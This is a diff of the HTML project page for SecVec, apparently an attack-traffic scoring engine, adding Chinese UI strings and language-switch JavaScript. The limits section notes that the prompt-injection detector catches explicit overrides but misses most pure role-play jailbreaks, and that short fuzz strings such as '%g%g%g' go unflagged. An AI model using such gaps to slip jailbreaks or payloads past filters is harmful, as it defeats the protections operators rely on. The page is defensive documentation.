+      "p4.d": "单遍 <code>asciiLowerAndInspect</code> 使 95%+ 未编码 JSON/代码/散文完全跳过 3 遍解码器；纯整数与 UUID/Hex 摘要在纯 Go 层直通合成向量（0 次 CGO 调用，仅 ~1.84 µs）。",
+      "p5.t": "列主序转置稀疏矩阵乘 (w1T)",
+      "p5.d": "模型加载时预转置 MLP 与多原型权重并预计算 16 种层块掩码逆范数；推理时直接跳过 75–85% 的零值维度列，非零列以 stride-1 连续触发 SIMD FMA（仅 4.59 µs）。",
+      "p6.t": "0 B/op 栈执行与全只读无锁并发",
+      "p6.d": "<code>sync.Pool</code> 复用暂存区，隐藏层 <code>[192]float32</code> 与原型点积全部驻留栈帧，运行时零堆分配、无任何全局锁或原子写争用，16–20 核跑出 14.11–15.98× 线性加速。",
+      "s6.k": "第 6 节 · 非阻断架构定位与能力边界诚实披露",
+      "s6.h2": "生产非阻断分诊联动原则与单包统计边界说明",
+      "s6.p": "可靠的安全基础设施必须清晰界定其工程职责与单包统计特征空间的客观物理边界。",
+      "b1.k": "非阻断分诊底座定位",
+      "b1.v": "<strong>SecVec 定位为“非阻断（Non-Blocking）”连续风险评分、告警富化分诊、字节级异常定位、边缘防 DDoS 画像隔离与未知流量聚类底座</strong>，而非单凭一个 <code>IsAttack</code> 布尔值直接硬拦截线上业务的独立阻断器。需执行线上阻断/限速时，应将 <code>T3/T4</code> 高可信分、<code>ParamHits</code> 参数位置、<code>EdgeGuard</code> 跨包累计分与精确语法解析器/WAF 规则联合裁决。",
+      "b2.k": "v0.2.4 全部门禁达成",
+      "b2.v": "全栈 8 模型零重叠 Holdout 误报率 <strong>0.00%</strong>（61 类，内置 5 模型共 <code>287.7 KB</code>）；野生复杂负样本误报率 <strong>0.38%</strong>（<code>7 / 1,845</code>）；<strong>40/40</strong> 正则/WAF 规则与 <strong>30/30</strong> 运维配置日志 <strong>0 误报、0 CWE 污染</strong>；<strong>32/32（100%）</strong>规则外壳夹带全数拦截；野生未见攻击检出率 <strong>92.69%</strong>；5–48KB 长文字节定位率 <strong>97.00%</strong>；16 核零分配吞吐 <strong>135.2 万 QPS</strong>、20 核流式带宽 <strong>21.85 Gbps</strong>。",
+      "b3.k": "孤立极短模糊词 (7.31% FNR)",
+      "b3.v": "对 <code>&le;7B</code> 孤立 SecLists 模糊测试词（如 <code>\"like\"</code>、<code>\"%g%g%g\"</code>）、无魔数前缀的基础类名（如 <code>java.lang.Object</code>，反序列化单包召回 68.4%）或孤立 PHP 函数名保持克制不硬报，以守护 <code>&lt;0.5%</code> 正常业务低误报底线；实战高频字典爆破由 <code>EdgeGuard</code> 会话滑窗与 <code>256d WireHighFreqFuzzer</code> 捕获。",
+      "b4.k": "纯散文角色扮演越狱",
+      "b4.v": "<code>AtkPromptInjection</code> 可稳定检出显式指令覆盖、系统提示词套取与分隔符逃逸，但不含任何指令覆盖锚点的纯文学故事/角色扮演越狱在统计向量空间检出率为 <strong>44.83%</strong>（13/29），高敏 LLM 业务需配合语义级护栏。",
+      "b5.k": "静态内置 C99 CGO 编译",
+      "b5.v": "为启用 <code>github.com/yaklang/minirehs</code> 的 C99 16 桶 Fat Teddy NEON/SSSE3 SIMD 与 Glushkov 位并行自动机，构建需开启 Go 默认的 <code>CGO_ENABLED=1</code>。全部 C99 源码均完整自包含于 Go 模块内部，宿主机<strong>无需安装任何外部动态库</strong>（无需预装 Hyperscan 或系统 PCRE2）。",
+      "s7.k": "第 7 节 · 快速接入与可训练扩展接口大全",
+      "s7.h2": "一键引入与纯 Go 训练、毫秒级增量学习、升降维及无监督聚类接口",
+      "s7.p": "无需 Python/PyTorch/ONNX 外部训练管线：支持纯 Go CPU ~25 秒全量训练、<strong>&lt;1 ms</strong> 在线小样本吸收 0-day 或业务专属白名单、128d→64d 免重训无损裁剪、未知灰区流量自动聚簇转正以及 <code>.svmodel</code> 原子热加载。",
+      "inst.t1": "Go 模块引入", "inst.t2": "运行精度与多核基准门禁", "inst.t3": "纯 Go 重训 5 个内置模型",
+      "inst.p1": "在 Go 1.22+ 项目中引入 <code>secvec</code>（默认 <code>CGO_ENABLED=1</code> 即可静态编译内置 C99 SIMD/MVS 自动机与 287.7 KB 预训练模型）：",
+      "inst.f1": "原生支持 <code>darwin/arm64</code>、<code>darwin/amd64</code>、<code>linux/amd64</code>、<code>linux/arm64</code> 与 <code>windows/amd64</code>，宿主机零动态库依赖。",
+      "inst.p2": "在本机一键跑通零重叠 Holdout 精度门禁、管理面反夹带测试与 <code>1 → 16</code> 核零分配吞吐基准：",
+      "inst.f2": "执行 <code>go run ./examples/04_wild_github_audit -split=wild_holdout</code> 可复核全量野生真实正负语料报告。",
+      "inst.p3": "使用纯 Go CPU 训练器从头确定性生成全部 5 个 <code>assets/*.svmodel</code> 模型制品（共 ~287.7 KB，耗时约 9–25 秒）：",
+      "inst.f3": "内置套娃共享前缀正则化、Hard-Negative Focal Loss、Fisher 层内方差加权与温度缩放校准。",
+      "ex.t1": "零分配分诊 & EdgeGuard 防 DDoS",
+      "ex.t2": "从零训练 · 免重训升降维 · <1ms 增量",
+      "ex.t3": "未知流量聚类转正 & 级联漏斗",
+      "ex.t4": "HTTP 双向归因 & 64KB 长文字节定位",
+      "s8.k": "第 8 节 · 制品可复现性与学术/工程引用",
+      "s8.h2": "本机一键复现命令与 BibTeX 引用",
+      "s8.p": "本专论页面展示的每一张图表、误报率、漏报根因与 1→20 核扩展曲线，均源自仓库内可直接执行的测试与基准套件。",
+      "rep.bar": "复现全部精度门禁、野生集盲测与 1→20 核扩展基准",
+      "foot.mit": "MIT 开源许可", "foot.engine": "底层驱动：minirehs Teddy SIMD + MVS",
+      "foot.dims": "256 维白皮书", "foot.fpfn": "误报/漏报报告", "foot.ex": "实战示例集"
+    }
+  };
+
+  // Snapshot original English innerHTML on first boot so switching EN <-> 中文 is 100% lossless
+  document.querySelectorAll("[data-i18n]").forEach(function (el) {
+    var k = el.getAttribute("data-i18n");
+    if (I18N.en[k] == null) {
+      I18N.en[k] = el.innerHTML;
+    }
+  });
+
+  function apply(lang) {
+    var dict = I18N[lang] || I18N.en;
     document.querySelectorAll("[data-i18n]").forEach(function (el) {
       var k = el.getAttribute("data-i18n");
-      I18N.zh[k] = el.innerHTML;
+      if (dict[k] != null) el.innerHTML = dict[k];
     });
-
-    function applyLang(lang) {
-      var dict = I18N[lang] || I18N.zh;
-      document.querySelectorAll("[data-i18n]").forEach(function (el) {
-        var k = el.getAttribute("data-i18n");
-        if (dict[k] != null) el.innerHTML = dict[k];
-      });
-      document.documentElement.setAttribute("lang", lang === "zh" ? "zh-CN" : "en");
-      document.documentElement.setAttribute("data-lang", lang);
-      if (TITLE[lang]) document.title = TITLE[lang];
-      var btn = document.getElementById("lang-toggle");
-      if (btn) {
-        var lbl = btn.querySelector(".lang-label");
-        if (lbl) lbl.textContent = lang === "zh" ? "EN" : "中文";
-        btn.setAttribute("aria-label", lang === "zh" ? "Switch to English" : "切换到中文");
-      }
-    }
-
-    var cur = "zh";
-    try { cur = localStorage.getItem(LANG_KEY) || "zh"; } catch (e) {}
-    applyLang(cur);
-
+    document.documentElement.setAttribute("lang", lang === "zh" ? "zh-CN" : "en");
+    document.documentElement.setAttribute("data-lang", lang);
+    if (TITLE[lang]) document.title = TITLE[lang];
     var btn = document.getElementById("lang-toggle");
     if (btn) {
-      btn.addEventListener("click", function () {
-        cur = cur === "zh" ? "en" : "zh";
-        try { localStorage.setItem(LANG_KEY, cur); } catch (e) {}
-        applyLang(cur);
-      });
+      var lbl = btn.querySelector(".lang-label");
+      if (lbl) lbl.textContent = lang === "zh" ? "EN" : "中文";
+      btn.setAttribute("aria-label", lang === "zh" ? "Switch to English" : "切换到中文");
     }
-  })();
+  }
+
+  function getLang() {
+    try { return localStorage.getItem(LANG_KEY) || "en"; } catch (e) { return "en"; }
+  }
+
+  var cur = getLang();
+  apply(cur);
+
+  var btn = document.getElementById("lang-toggle");
+  if (btn) {
+    btn.addEventListener("click", function () {
+      cur = cur === "zh" ? "en" : "zh";
+      try { localStorage.setItem(LANG_KEY, cur); } catch (e) {}
+      apply(cur);
+    });
+  }
+})();
 </script>
 <script src="assets/js/matrix.js" defer></script>
 <script src="assets/js/effects.js" defer></script>
+<script src="assets/js/charts.js" defer></script>
 </body>
 </html>
